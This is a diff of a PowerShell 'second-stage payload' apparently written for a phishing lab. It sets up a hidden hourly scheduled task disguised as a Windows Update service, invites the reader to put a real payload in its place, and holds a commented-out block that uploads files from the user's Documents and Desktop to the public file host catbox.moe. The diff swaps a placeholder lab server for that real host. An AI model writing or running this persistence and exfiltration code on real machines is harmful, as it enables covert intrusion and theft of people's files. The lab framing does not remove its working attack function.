@@ -1,93 +1,126 @@
+<#
+.SYNOPSIS
+    Corrected second-stage payload for phishing lab.
+    Demonstrates persistence and exfiltration with proper error handling.
+.NOTES
+    Author: Lab Instructor
+    Purpose: Educational - Use only in controlled environments.
+#>
+
 # ----------------------------------------------------------------------
-# CONFIGURATION - 
+# CONFIGURATION - Change these to match your lab setup
 # ----------------------------------------------------------------------
-$exfilServer = "http://your-lab-server:8080"    # Where exfiltrated data would be sent
-$taskName    = "WindowsUpdateTask"              # Name of the persistence task
-$sampleFiles = @(
-    "$env:USERPROFILE\Documents\sample.docx",
-    "$env:USERPROFILE\Desktop\notes.txt"
-)
+$exfilServer = "http://your-lab-server:8080"   # Leave as-is if using catbox.moe (see exfiltration function)
+$taskName    = "WindowsUpdateTask"              # Persistence task name
 # ----------------------------------------------------------------------
 
-# Ensure we write something to the console so the student can see activity
 Write-Host "[Simulation] PowerShell payload started." -ForegroundColor Cyan
 
 # ----------------------------------------------------------------------
-# FUNCTION: Persistence via Scheduled Task
+# FUNCTION: Persistence via Scheduled Task (Corrected)
 # ----------------------------------------------------------------------
 function Setup-Persistence {
     Write-Host "[Simulation] Creating persistence mechanism..." -ForegroundColor Yellow
 
-    # Create a scheduled task that runs every hour, every day
+    # Create a trigger that runs daily at 09:00 and repeats every hour for 24 hours
+    # (Adjust as needed: remove repetition for a simple daily task)
+    $startTime = (Get-Date "09:00").ToString("HH:mm")
+    $trigger = New-ScheduledTaskTrigger -Once -At $startTime `
+        -RepetitionInterval (New-TimeSpan -Hours 1) `
+        -RepetitionDuration (New-TimeSpan -Days 1)
+
+    # Action: run a benign PowerShell command (replace with actual payload if desired)
     $action = New-ScheduledTaskAction -Execute "powershell.exe" `
         -Argument "-WindowStyle Hidden -Command `"Write-Host 'Persistence check'`""
 
-    $trigger = New-ScheduledTaskTrigger -Daily -At "09:00" `
-        -RepetitionInterval (New-TimeSpan -Hours 1) `
-        -RepetitionDuration (New-TimeSpan -Days 365)
-
     $settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries
 
-    # Register the task with a description that looks legitimate
-    Register-ScheduledTask -TaskName $taskName `
-        -Action $action `
-        -Trigger $trigger `
-        -Settings $settings `
-        -Description "Windows Update Service" `
-        -Force
+    # Register the task
+    try {
+        Register-ScheduledTask -TaskName $taskName `
+            -Action $action `
+            -Trigger $trigger `
+            -Settings $settings `
+            -Description "Windows Update Service" `
+            -Force
+        Write-Host "[Simulation] Scheduled task '$taskName' created." -ForegroundColor Green
+    }
+    catch {
+        Write-Warning "[Simulation] Failed to create scheduled task: $_"
+    }
 
-    Write-Host "[Simulation] Scheduled task '$taskName' created." -ForegroundColor Green
-
-    # (Optional) Log the creation in the Windows Event Log for detection
-    Write-EventLog -LogName Application -Source "Windows Update" -EventId 1000 -EntryType Information `
-        -Message "Windows Update task registered successfully." -ErrorAction SilentlyContinue
+    # Optional: Log to Windows Event Log (requires admin rights to create source)
+    # Uncomment only if running as administrator
+    # if (-not [System.Diagnostics.EventLog]::SourceExists("Windows Update")) {
+    #     New-EventLog -LogName Application -Source "Windows Update"
+    # }
+    # Write-EventLog -LogName Application -Source "Windows Update" -EventId 1000 -EntryType Information `
+    #     -Message "Windows Update task registered successfully." -ErrorAction SilentlyContinue
 }
 
 # ----------------------------------------------------------------------
-# FUNCTION: Simulate File Exfiltration
+# FUNCTION: Simulate File Exfiltration (with robust paths)
 # ----------------------------------------------------------------------
 function Simulate-Exfiltration {
     Write-Host "[Simulation] Starting file exfiltration..." -ForegroundColor Yellow
 
+    # Use reliable paths
+    $documents = [Environment]::GetFolderPath("MyDocuments")
+    $desktop   = [Environment]::GetFolderPath("Desktop")
+
+    $sampleFiles = @(
+        "$documents\sample.docx",
+        "$desktop\notes.txt"
+    )
+
     # Create sample files if they don't exist
     if (-not (Test-Path $sampleFiles[0])) {
-        "This is a sample document for phishing simulation." | Out-File $sampleFiles[0]
+        "This is a sample document for phishing simulation." | Out-File $sampleFiles[0] -Encoding UTF8
         Write-Host "[Simulation] Created sample file: $($sampleFiles[0])" -ForegroundColor Gray
     }
     if (-not (Test-Path $sampleFiles[1])) {
-        "Sample notes file for exfiltration demo." | Out-File $sampleFiles[1]
+        "Sample notes file for exfiltration demo." | Out-File $sampleFiles[1] -Encoding UTF8
         Write-Host "[Simulation] Created sample file: $($sampleFiles[1])" -ForegroundColor Gray
     }
 
-    # For each file, simulate exfiltration (read and optionally POST)
+    # Exfiltration simulation (to catbox.moe)
     foreach ($file in $sampleFiles) {
         if (Test-Path $file) {
-            $content = Get-Content $file -Raw
             $fileName = Split-Path $file -Leaf
             $fileSize = (Get-Item $file).Length
-
             Write-Host "[Simulation] Would exfiltrate: $fileName ($fileSize bytes)" -ForegroundColor Cyan
 
-            # If you have a real HTTP server to capture traffic, uncomment the block below
+            # Uncomment below to actually upload to catbox.moe
             <#
             try {
-                $body = @{
-                    file    = $fileName
-                    content = $content
-                    host    = $env:COMPUTERNAME
-                    user    = $env:USERNAME
-                } | ConvertTo-Json
+                $uri = "https://catbox.moe/user/api.php"
+                $boundary = [System.Guid]::NewGuid().ToString()
+                $lineBreak = "`r`n"
+                $contentType = "multipart/form-data; boundary=$boundary"
 
-                Invoke-RestMethod -Uri "$exfilServer/upload" -Method Post -Body $body -ContentType "application/json"
-                Write-Host "[Simulation] Exfiltrated $fileName to $exfilServer" -ForegroundColor Green
+                $bodyLines = @(
+                    "--$boundary",
+                    "Content-Disposition: form-data; name=`"reqtype`"",
+                    "",
+                    "fileupload",
+                    "--$boundary",
+                    "Content-Disposition: form-data; name=`"fileToUpload`"; filename=`"$fileName`"",
+                    "Content-Type: application/octet-stream",
+                    "",
+                    [System.IO.File]::ReadAllText($file),
+                    "--$boundary--"
+                ) -join $lineBreak
+
+                $response = Invoke-RestMethod -Uri $uri -Method Post -ContentType $contentType -Body $bodyLines
+                Write-Host "[Simulation] Upload successful! File URL: $response" -ForegroundColor Green
+                $response | Out-File -FilePath "$env:TEMP\exfil_urls.txt" -Append
             }
             catch {
-                Write-Warning "[Simulation] Failed to send $fileName : $_"
+                Write-Warning "[Simulation] Upload failed: $_"
             }
             #>
         }
     }
-
     Write-Host "[Simulation] Exfiltration simulation complete." -ForegroundColor Green
 }
 
@@ -99,23 +132,23 @@ function Reset-Lab {
     Unregister-ScheduledTask -TaskName $taskName -Confirm:$false -ErrorAction SilentlyContinue
 
     Write-Host "[Cleanup] Removing sample files..." -ForegroundColor Magenta
-    foreach ($file in $sampleFiles) {
+    $documents = [Environment]::GetFolderPath("MyDocuments")
+    $desktop   = [Environment]::GetFolderPath("Desktop")
+    $files = @("$documents\sample.docx", "$desktop\notes.txt")
+    foreach ($file in $files) {
         if (Test-Path $file) { Remove-Item $file -Force -ErrorAction SilentlyContinue }
     }
-
     Write-Host "[Cleanup] Lab environment reset." -ForegroundColor Green
 }
 
 # ----------------------------------------------------------------------
 # MAIN EXECUTION
 # ----------------------------------------------------------------------
-# Check if the script was run with the "-reset" argument for cleanup
 if ($args[0] -eq "-reset") {
     Reset-Lab
     exit
 }
 
-# Normal payload execution
 Setup-Persistence
 Simulate-Exfiltration
 
